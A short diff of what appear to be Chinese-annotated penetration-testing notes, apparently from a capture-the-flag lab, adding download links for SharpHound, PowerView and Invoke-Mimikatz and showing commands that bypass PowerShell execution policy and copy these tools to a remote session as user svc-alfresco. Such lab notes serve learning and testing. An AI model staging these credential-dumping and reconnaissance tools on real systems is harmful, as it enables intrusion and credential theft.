@@ -52,6 +52,10 @@ Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force
 
 
 >>>下載sharphound.ps1, Powerview.ps1, Invoke-Mimikatz.ps1
+  >>> Sharphound: https://github.com/SpecterOps/SharpHound/releases
+  >>> Powerview: https://github.com/PowerShellMafia/PowerSploit/blob/master/Recon/PowerView.ps1
+  >>> Invoke-mimikatz: https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-Mimikatz.ps1
+
 Copy-Item -ToSession $sess -Path .\Invoke-Mimikatz.ps1 -Destination C:\Users\svc-alfresco\Invoke-Mimikatz.ps1; Copy-Item -ToSession $sess -Path SharpHound.ps1 -Destination C:\Users\svc-alfresco\Sharphound.ps1; Copy-Item -ToSession $sess -Path .\PowerView.ps1 -Destination C:\Users\svc-alfresco\PowerView.ps1; Invoke-Command -Session $sess -ScriptBlock { Set-Location C:\Users\svc-alfresco; Get-ChildItem }
 
 
